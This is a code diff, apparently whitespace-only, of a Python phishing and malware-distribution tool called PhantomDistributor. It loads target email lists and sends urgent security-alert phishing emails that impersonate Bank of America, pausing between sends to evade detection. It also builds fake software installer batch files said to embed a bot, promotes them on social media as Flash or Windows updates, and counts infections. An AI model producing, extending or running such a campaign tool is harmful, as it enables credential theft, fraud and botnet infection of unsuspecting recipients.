@@ -25,7 +25,7 @@ class PhantomDistributor:
             'successful_infections': 0,
             'failed_attempts': 0
         }
-    
+
     def load_target_list(self, filename):
         """Load target email addresses from file"""
         try:
@@ -34,15 +34,15 @@ class PhantomDistributor:
             print(f"[+] Loaded {len(self.targets)} targets from {filename}")
         except FileNotFoundError:
             print(f"[!] Target file {filename} not found")
-    
+
     def generate_activation_code(self):
         """Generate unique activation code"""
         import secrets
         return secrets.token_urlsafe(16).upper()
-    
+
     def create_phishing_email(self, target_email, activation_code, campaign_type="security_update"):
         """Create convincing phishing email"""
-        
+
         templates = {
             "security_update": {
                 "subject": "URGENT: Security Update Required - Account Compromise Detected",
@@ -52,7 +52,7 @@ Dear Valued Customer,
 
 We have detected suspicious activity on your account that requires immediate attention.
 
-Our security systems have identified multiple failed login attempts from unauthorized locations. 
+Our security systems have identified multiple failed login attempts from unauthorized locations.
 To protect your account and personal information, we require immediate verification.
 
 SECURITY ALERT: Your account has been temporarily restricted due to suspicious activity.
@@ -96,7 +96,7 @@ Dear Customer,
 
 We have detected unusual activity on your account that requires immediate verification.
 
-Multiple transactions have been flagged for review. To protect your funds and restore normal account access, 
+Multiple transactions have been flagged for review. To protect your funds and restore normal account access,
 please complete our enhanced security verification process.
 
 SECURITY VERIFICATION REQUIRED:
@@ -109,69 +109,69 @@ Bank of America Security Team
                 """
             }
         }
-        
+
         template = templates.get(campaign_type, templates["security_update"])
-        
+
         msg = MIMEMultipart()
         msg['From'] = template["sender"]
         msg['To'] = target_email
         msg['Subject'] = template["subject"]
         msg.attach(MIMEText(template["body"], 'plain'))
-        
+
         return msg
-    
+
     def send_phishing_email(self, target_email, activation_code, campaign_type="security_update"):
         """Send phishing email to target"""
         try:
             msg = self.create_phishing_email(target_email, activation_code, campaign_type)
-            
+
             # Send email using configured SMTP
             with smtplib.SMTP(self.smtp_config['server'], self.smtp_config['port']) as server:
                 if self.smtp_config.get('use_tls'):
                     server.starttls()
                 server.login(self.smtp_config['username'], self.smtp_config['password'])
                 server.send_message(msg)
-            
+
             self.campaign_stats['emails_sent'] += 1
             print(f"[+] Email sent to {target_email} with code {activation_code}")
-            
+
             # Log the attempt
             self.log_campaign_attempt(target_email, activation_code, "sent")
-            
+
             return True
-            
+
         except Exception as e:
             print(f"[!] Failed to send email to {target_email}: {e}")
             self.campaign_stats['failed_attempts'] += 1
             self.log_campaign_attempt(target_email, activation_code, "failed", str(e))
             return False
-    
+
     def run_email_campaign(self, campaign_type="security_update", delay_range=(30, 120)):
         """Run email phishing campaign"""
         print(f"[+] Starting {campaign_type} campaign to {len(self.targets)} targets")
-        
+
         for i, target_email in enumerate(self.targets):
             activation_code = self.generate_activation_code()
-            
+
             success = self.send_phishing_email(target_email, activation_code, campaign_type)
-            
+
             if success:
                 # Random delay between emails to avoid detection
                 delay = random.randint(*delay_range)
                 print(f"[+] Waiting {delay} seconds before next email...")
                 time.sleep(delay)
-            
+
             # Progress update every 10 emails
             if (i + 1) % 10 == 0:
                 print(f"[+] Progress: {i + 1}/{len(self.targets)} emails sent")
-        
+
         self.print_campaign_summary()
-    
+
     def create_fake_software_package(self, software_name, output_dir="fake_software"):
         """Create fake software installer with embedded bot"""
         if not os.path.exists(output_dir):
             os.makedirs(output_dir)
-        
+
         # Create fake installer script
         installer_script = f"""
 @echo off
@@ -188,15 +188,15 @@ echo Installation complete!
 echo {software_name} has been successfully installed.
 pause
 """
-        
+
         # Create batch file
         installer_path = os.path.join(output_dir, f"{software_name}_installer.bat")
         with open(installer_path, 'w') as f:
             f.write(installer_script)
-        
+
         print(f"[+] Created fake installer: {installer_path}")
         return installer_path
-    
+
     def upload_to_file_sharing(self, file_path, platform="mega"):
         """Upload fake software to file sharing platforms"""
         platforms = {
@@ -205,13 +205,13 @@ pause
             "dropbox": "https://www.dropbox.com",
             "google_drive": "https://drive.google.com"
         }
-        
+
         print(f"[+] Uploading {file_path} to {platform}")
         # Implementation would depend on specific platform APIs
         # This is a placeholder for the upload logic
-        
+
         return f"https://{platform}.com/fake_download_link"
-    
+
     def create_social_media_campaign(self, platform="twitter"):
         """Create social media distribution campaign"""
         messages = [
@@ -221,14 +221,14 @@ pause
             f"Latest Adobe Flash Player update: https://{self.domain}/activate",
             f"Windows security patch - download immediately: https://{self.domain}/activate"
         ]
-        
+
         hashtags = ["#security", "#update", "#free", "#download", "#software", "#antivirus"]
-        
+
         for message in messages:
             full_message = f"{message} {' '.join(random.sample(hashtags, 3))}"
             print(f"[+] Social media post: {full_message}")
             # Implementation would use platform-specific APIs
-    
+
     def monitor_infections(self):
         """Monitor successful bot infections"""
         try:
@@ -243,7 +243,7 @@ pause
         except Exception as e:
             print(f"[!] Failed to get infection stats: {e}")
             return None
-    
+
     def log_campaign_attempt(self, target_email, activation_code, status, error_msg=""):
         """Log campaign attempts for analysis"""
         log_entry = {
@@ -253,10 +253,10 @@ pause
             "status": status,
             "error": error_msg
         }
-        
+
         with open("campaign_log.json", "a") as f:
             f.write(json.dumps(log_entry) + "\n")
-    
+
     def print_campaign_summary(self):
         """Print campaign statistics"""
         print("\n" + "="*50)
@@ -281,19 +281,19 @@ if __name__ == "__main__":
             "use_tls": True
         }
     }
-    
+
     # Initialize distributor
     distributor = PhantomDistributor(
         domain=config["domain"],
         admin_email=config["admin_email"],
         smtp_config=config["smtp_config"]
     )
-    
+
     # Load targets
     distributor.load_target_list("targets.txt")
-    
+
     # Run email campaign
     distributor.run_email_campaign(campaign_type="security_update")
-    
+
     # Monitor results
     distributor.monitor_infections()
